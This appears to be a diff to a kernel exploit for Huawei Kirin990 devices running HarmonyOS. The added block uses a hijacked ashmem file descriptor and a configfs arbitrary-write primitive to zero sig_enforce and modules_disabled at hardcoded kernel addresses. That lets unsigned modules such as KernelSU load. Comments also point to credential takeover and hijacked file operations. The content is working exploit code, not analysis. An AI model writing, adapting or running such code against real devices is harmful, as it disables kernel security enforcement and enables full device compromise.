@@ -528,6 +528,32 @@ int try_cfi_stage(void) {
                it + TS_TASKS_OFF);
   }
 
+  /* KSU loading gate (ported from EBG-AN00/OXF-AN10, 2026-11-29).
+   * HarmonyOS rejects unsigned .ko while sig_enforce==1.  Both are plain
+   * .data ints, so the configfs primitive can clear them here -- while the
+   * hijacked ashmem fd is still alive.  Addresses verified for this kernel
+   * (identical to EBG-AN00: same kirin990 5.10.43 baseline):
+   *   sig_enforce      @ 0x03834858
+   *   modules_disabled @ 0x03df5c14
+   *   module_blacklist @ 0x03df5c18  (read-only probe) */
+  {
+    uint32_t z32g = 0;
+    const uintptr_t se = canon_addr(KIMAGE_TEXT_BASE + 0x03834858ULL);
+    const uintptr_t md = canon_addr(KIMAGE_TEXT_BASE + 0x03df5c14ULL);
+    const uintptr_t mb = canon_addr(KIMAGE_TEXT_BASE + 0x03df5c18ULL);
+    uint32_t rs1 = 0xffffffffu, rm1 = 0xffffffffu, rb1 = 0xffffffffu;
+    configfs_read_once(fd, se, &rs1, 4);
+    ssize_t ws = configfs_write_once(fd, se, &z32g, 4);
+    configfs_read_once(fd, se, &rs1, 4);
+    ssize_t wm = configfs_write_once(fd, md, &z32g, 4);
+    configfs_read_once(fd, md, &rm1, 4);
+    configfs_read_once(fd, mb, &rb1, 4);
+    pr_success("gate: sig_enforce=%u (w=%zd) modules_disabled=%u (w=%zd) "
+               "blacklist=%u\n",
+               rs1, ws, rm1, wm, rb1);
+    fsync(1);
+  }
+
   /* DIAG_READ: live-verify the usercopy switches and cred_jar geometry using
    * the still-hijacked ashmem fd (misc_fops already restored, so exiting here
    * leaves no dangling fops).  Stops before any cred takeover / hvc / pipe. */
